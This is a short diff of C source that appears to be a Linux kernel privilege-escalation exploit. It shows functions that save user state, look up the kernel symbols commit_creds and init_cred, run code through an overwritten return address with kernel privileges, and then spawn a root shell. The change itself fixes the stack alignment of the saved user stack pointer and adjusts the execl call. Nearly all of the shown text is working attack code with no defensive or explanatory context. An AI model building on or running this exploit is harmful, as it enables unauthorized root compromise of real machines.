@@ -49,7 +49,7 @@ void save_state(void)
 void get_shell(void)
 {
     printf("[+] uid=%d\n", getuid());   /* should be 0 */
-    execl("/bin/sh", "/bin/sh", NULL);
+    execl("/bin/sh", "sh", NULL);
 }
 
 /* the overwritten return address points here; runs with kernel privileges */
@@ -72,6 +72,8 @@ void escalate(void)
 int main(void)
 {
     save_state();                                   /* step 0: remember the way home */
+    user_sp = (user_sp & ~0xFUL) - 8; /* fix alignment */
+
     commit_creds = (void (*)(void *))ksym("commit_creds");
     init_cred    = ksym("init_cred");
 
